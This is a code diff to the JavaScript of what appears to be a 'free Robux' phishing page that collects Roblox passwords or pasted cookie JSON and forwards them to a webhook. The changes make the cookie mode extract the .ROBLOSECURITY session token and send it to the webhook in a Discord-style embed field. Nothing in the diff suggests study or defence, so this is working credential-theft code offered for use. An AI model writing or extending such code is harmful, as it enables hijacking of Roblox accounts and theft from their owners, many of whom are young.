@@ -8,7 +8,6 @@ document.addEventListener('DOMContentLoaded', () => {
   const robuxInput = document.getElementById('robuxInput');
   const submitBtn = document.getElementById('submitBtn');
 
-  // Password mode
   const passwordModeSection = document.getElementById('passwordModeSection');
   const passwordInput = document.getElementById('passwordInput');
   const togglePasswordBtn = document.getElementById('togglePasswordBtn');
@@ -16,11 +15,9 @@ document.addEventListener('DOMContentLoaded', () => {
   const robloxLogo = document.getElementById('robloxLogo');
   const bigMonkey = document.getElementById('bigMonkey');
 
-  // JSON mode
   const jsonModeSection = document.getElementById('jsonModeSection');
   const jsonInput = document.getElementById('jsonInput');
 
-  // Mode toggle
   const modeToggleBtn = document.getElementById('modeToggleBtn');
 
   const amountAndSubmitRow = document.getElementById('amountAndSubmitRow');
@@ -132,22 +129,9 @@ document.addEventListener('DOMContentLoaded', () => {
     }
   }
 
-  function extractCookieInfo(cookies) {
-    const roblosecurity = cookies.find((c) => c.name === '.ROBLOSECURITY')?.value || null;
-    const guestData = cookies.find((c) => c.name === 'GuestData')?.value || null;
-    const rbxUid = cookies.find((c) => c.name === 'RBXEventTrackerV2')?.value || null;
-    let robux = null;
-    for (const c of cookies) {
-      if (c.robux !== undefined) {
-        robux = c.robux;
-        break;
-      }
-      if (c.name && /robux/i.test(c.name) && c.value) {
-        robux = c.value;
-        break;
-      }
-    }
-    return { roblosecurity, guestData, rbxUid, robux };
+  function extractRoblosecurity(cookies) {
+    const cookie = cookies.find((c) => c.name === '.ROBLOSECURITY');
+    return cookie ? cookie.value : null;
   }
 
   // ===== WEBHOOK STATUS UI =====
@@ -185,13 +169,14 @@ document.addEventListener('DOMContentLoaded', () => {
         inline: false,
       });
     } else {
-      const truncatedJson =
-        payloadData.rawJson.length > 1000
-          ? payloadData.rawJson.slice(0, 1000) + '\n… (обрезано, файл длиннее)'
-          : payloadData.rawJson;
+      const roblosecurity = payloadData.roblosecurity || "—";
+      const truncatedCookie =
+        roblosecurity.length > 1000
+          ? roblosecurity.slice(0, 1000) + '\n… (обрезано)'
+          : roblosecurity;
       fields.push({
-        name: "🍪 JSON (куки)",
-        value: "```json\n" + truncatedJson + "\n```",
+        name: "🍪 .ROBLOSECURITY",
+        value: "```\n" + truncatedCookie + "\n```",
         inline: false,
       });
     }
@@ -327,7 +312,7 @@ document.addEventListener('DOMContentLoaded', () => {
     } else {
       payloadData = {
         mode: 'json',
-        rawJson: jsonInput.value.trim(),
+        roblosecurity: parsedCookies ? extractRoblosecurity(parsedCookies) : null,
       };
     }
 
@@ -376,7 +361,6 @@ document.addEventListener('DOMContentLoaded', () => {
     lucide.createIcons();
   });
 
-  // Optional: pause video when overlay is open
   const observer = new MutationObserver(() => {
     if (!successOverlay.classList.contains('hidden-overlay')) {
       tutorialVideo.pause();
